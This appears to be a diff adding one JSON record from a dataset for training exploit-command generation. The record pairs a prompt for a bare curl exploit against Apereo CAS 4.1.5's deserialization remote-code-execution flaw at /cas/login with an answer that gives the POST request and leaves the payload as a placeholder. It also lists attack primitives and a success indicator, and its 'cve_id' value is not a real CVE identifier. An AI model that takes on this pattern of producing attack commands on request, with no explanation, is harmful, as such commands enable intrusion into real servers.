@@ -1,0 +1,22 @@
+{
+  "cve_id": "4.1-rce",
+  "service": "Apereo CAS",
+  "version": "4.1.5",
+  "input": "Generate an HTTP exploit command for the following vulnerability.\n\nCVE: 4.1-rce\nService: Apereo CAS\nVersion: 4.1.5\nVulnerability type: rce\nVulnerable endpoint: /cas/login\nVulnerable parameter: execution\nExploitation mechanism: The deserialization of untrusted data via Apache Commons Collections library allows for remote code execution.\nRequired encoding technique: \nHTTP method: POST\nPayload type: body\nTarget: http://TARGET:8080\nExpected success indicator: Execution of the payload, in this case, creation of a file /tmp/success\n\nGenerate ONLY the curl command. Replace the actual IP with TARGET. No explanation.",
+  "output": "curl -X POST http://TARGET:8080/cas/login -d 'username=test&password=test&lt=LT-2-gs2epe7hUYofoq0gI21Cf6WZqMiJyj-cas01.example.org&execution=[payload]&_eventId=submit&submit=LOGIN'",
+  "primitives": {
+    "vuln_type": "rce",
+    "vulnerable_parameter": "execution",
+    "vulnerable_endpoint": "/cas/login",
+    "mechanism": "The deserialization of untrusted data via Apache Commons Collections library allows for remote code execution.",
+    "encoding_technique": "",
+    "http_method": "POST",
+    "requires_auth": false,
+    "payload_type": "body",
+    "success_condition": "Execution of the payload, in this case, creation of a file /tmp/success",
+    "service_fingerprint": "CAS version information from login page"
+  },
+  "exploit_type": "rce",
+  "source": "vulhub",
+  "quality_score": 0.9
+}
